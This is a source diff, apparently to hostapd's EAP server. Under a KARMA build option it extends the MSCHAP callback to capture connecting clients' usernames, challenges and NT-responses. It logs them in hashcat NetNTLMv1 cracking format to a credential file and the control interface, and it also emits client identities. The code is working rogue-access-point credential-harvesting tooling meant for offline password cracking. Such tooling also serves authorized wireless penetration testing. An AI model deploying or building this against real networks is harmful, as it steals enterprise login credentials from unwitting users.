@@ -2070,26 +2070,60 @@ void eap_server_clear_identity(struct eap_sm *sm)
 }
 
 
-#ifdef CONFIG_TESTING_OPTIONS
+#if defined(CONFIG_TESTING_OPTIONS) || defined(CONFIG_KARMA)
 void eap_server_mschap_rx_callback(struct eap_sm *sm, const char *source,
 				   const u8 *username, size_t username_len,
 				   const u8 *challenge, const u8 *response)
 {
-	char hex_challenge[30], hex_response[90], user[100];
+	char hex_challenge[30], hex_response[90], user[256];
+	char hex_challenge_raw[20], hex_response_raw[50];
 
-	/* Print out Challenge and Response in format supported by asleap. */
+	/* Print out Challenge and Response for hashcat/john cracking.
+	 * Challenge is always 8 bytes (ChallengeHash for MSCHAPv2,
+	 * raw challenge for MSCHAPv1). Response is 24 bytes (NT-Response). */
 	if (username)
 		printf_encode(user, sizeof(user), username, username_len);
 	else
 		user[0] = '\0';
 	wpa_snprintf_hex_sep(hex_challenge, sizeof(hex_challenge),
-			     challenge, sizeof(challenge), ':');
+			     challenge, 8, ':');
 	wpa_snprintf_hex_sep(hex_response, sizeof(hex_response), response, 24,
 			     ':');
-	wpa_printf(MSG_DEBUG, "[%s/user=%s] asleap -C %s -R %s",
+	/* Raw hex (no separators) for hashcat format */
+	wpa_snprintf_hex(hex_challenge_raw, sizeof(hex_challenge_raw),
+			 challenge, 8);
+	wpa_snprintf_hex(hex_response_raw, sizeof(hex_response_raw),
+			 response, 24);
+	wpa_printf(MSG_DEBUG, "[%s/user=%s] challenge %s response %s",
 		   source, user, hex_challenge, hex_response);
+
+#ifdef CONFIG_KARMA
+	/* Log hashcat mode 5500 (NetNTLMv1) cracking format:
+	 *   user:::lm_resp:nt_resp:server_challenge
+	 *   LM response is 16 zero bytes (unused in WPA Enterprise).
+	 *   MSCHAPv2 ChallengeHash goes in server_challenge position.
+	 */
+	karma_log_eap_cred(sm,
+			   "sa=" MACSTR " identity=%s source=%s "
+			   "challenge=%s response=%s "
+			   "hashcat=%s:::"
+			   "00000000000000000000000000000000"
+			   ":%s:%s",
+			   MAC2STR(sm->peer_addr), user, source,
+			   hex_challenge, hex_response,
+			   user, hex_response_raw, hex_challenge_raw);
+	wpa_msg(sm->cfg->msg_ctx, MSG_INFO, KARMA_EAP_CRED
+		"sa=" MACSTR " method=%s identity=%s "
+		"challenge=%s response=%s "
+		"hashcat=%s:::"
+		"00000000000000000000000000000000"
+		":%s:%s",
+		MAC2STR(sm->peer_addr), source, user,
+		hex_challenge, hex_response,
+		user, hex_response_raw, hex_challenge_raw);
+#endif /* CONFIG_KARMA */
 }
-#endif /* CONFIG_TESTING_OPTIONS */
+#endif /* CONFIG_TESTING_OPTIONS || CONFIG_KARMA */
 
 
 void eap_server_config_free(struct eap_config *cfg)
@@ -2100,5 +2134,48 @@ void eap_server_config_free(struct eap_config *cfg)
 	os_free(cfg->eap_fast_a_id);
 	os_free(cfg->eap_fast_a_id_info);
 	os_free(cfg->server_id);
+#ifdef CONFIG_KARMA
+	os_free(cfg->karma_eap_cred_file);
+#endif /* CONFIG_KARMA */
 	os_free(cfg);
 }
+
+
+#ifdef CONFIG_KARMA
+void karma_log_eap_cred(struct eap_sm *sm, const char *fmt, ...)
+{
+	FILE *f;
+	va_list ap;
+	struct os_time t;
+	char buf[512];
+
+	va_start(ap, fmt);
+	vsnprintf(buf, sizeof(buf), fmt, ap);
+	va_end(ap);
+
+	if (sm->cfg && sm->cfg->karma_eap_cred_file) {
+		f = fopen(sm->cfg->karma_eap_cred_file, "a");
+		if (!f) {
+			wpa_printf(MSG_ERROR,
+				   "KARMA: Failed to open credential file '%s'",
+				   sm->cfg->karma_eap_cred_file);
+		} else {
+			os_get_time(&t);
+			fprintf(f, "[%ld] %s\n", (long) t.sec, buf);
+			fclose(f);
+		}
+	}
+
+	wpa_msg(sm->cfg->msg_ctx, MSG_INFO, KARMA_EAP_CRED
+		"sa=" MACSTR " %s",
+		MAC2STR(sm->peer_addr), buf);
+}
+
+
+void karma_emit_eap_identity(struct eap_sm *sm, const char *identity)
+{
+	wpa_msg(sm->cfg->msg_ctx, MSG_INFO, KARMA_EAP_IDENTITY
+		"sa=" MACSTR " identity=%s",
+		MAC2STR(sm->peer_addr), identity);
+}
+#endif /* CONFIG_KARMA */
